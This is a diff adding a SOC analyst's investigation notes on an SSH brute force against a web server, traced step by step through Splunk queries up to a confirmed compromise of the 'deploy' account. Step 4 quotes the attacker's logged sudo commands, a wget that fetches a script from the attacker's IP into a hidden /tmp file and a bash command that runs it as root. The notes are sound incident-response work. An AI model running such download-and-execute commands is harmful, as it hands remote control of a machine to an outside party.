@@ -1,0 +1,82 @@
+TICKET #1043 - INVESTIGATION NOTES
+==================================
+Alert: "Multiple failed SSH logins on WEB01"
+Server: WEB01 (10.10.30.10), Linux, company website, exposed to the internet
+Log date: 16 Dec 2026 (times in UTC)
+Splunk index: novatech-logs
+Status: IN PROGRESS - unauthorized access confirmed (intrusion)
+STEP 1 - Where do the failed logins come from?
+----------------------------------------------
+Search:
+  
+index="novatech-logs" action=failed
+  
+| stats count by src_ip
+  
+| sort -count
+How I got to action=failed: I opened the "action" field in the field
+list on the left and checked which values exist.
+Result: 91.240.118.172 has 160 failed attempts. Every other IP has a
+single attempt (normal internet scanners, background noise).
+Conclusion: SSH brute force from 91.240.118.172.
+STEP 2 - Which accounts did it try?
+-----------------------------------
+Search:
+  
+index="novatech-logs" src_ip=91.240.118.172
+  
+| stats count by user
+Result: 6 accounts: root, admin, ubuntu, deploy, test, postgres.
+Classic names attackers try on any Linux server.
+STEP 3 - Did it get in?
+-----------------------
+Search:
+  
+index="novatech-logs" src_ip=91.240.118.172 action="accepted"
+  
+| table timestamp action user
+Result: YES. Successful login on the "deploy" account at 02:16:45 UTC.
+The attack took about 7 minutes (first attempt 02:10:03, last failure
+02:16:42).
+False positive check:
+  
+index="novatech-logs" log_type="linux:auth" user=deploy action=failed
+  
+| stats count by action
+Result: 32 failed attempts on the deploy account, a few seconds apart
+(also checked by timestamp), then one successful login.
+A person who forgot their password does not fail 32 times in 7 minutes.
+Conclusion: TRUE POSITIVE, not a false positive.
+>>> INTRUSION CONFIRMED on WEB01, compromised account: deploy <<<
+STEP 4 - What did the attacker do after logging in?  (IN PROGRESS)
+------------------------------------------------------------------
+Idea: after the login, the attacker's IP no longer shows up in the logs.
+The commands are logged under the account name, so I switch the pivot:
+search by account (deploy), not by IP.
+Search:
+  
+index="novatech-logs" log_type="linux:auth" user=deploy process=sudo
+  
+| table user timestamp message
+Result: 2 commands run with sudo (as root) right after the login.
+Command 1 (02:17:25):
+  
+COMMAND=/usr/bin/wget http://91.240.118.172/x.sh -O /tmp/.x.sh
+  - 
+wget = downloads a file from the internet
+  - 
+downloads the script x.sh from 91.240.118.172, the SAME IP that ran
+    
+the brute force (160 attempts, 32 on deploy)
+  - 
+saves it as /tmp/.x.sh; the leading dot = HIDDEN file
+Command 2 (02:17:40):
+  
+COMMAND=/bin/bash /tmp/.x.sh
+  - 
+runs the downloaded script with root privileges
+  - 
+the attacker now has full control of WEB01
+Next: did anything else happen AFTER the script?
+  
+(the script runs as root, so the traces may show up under user=root)
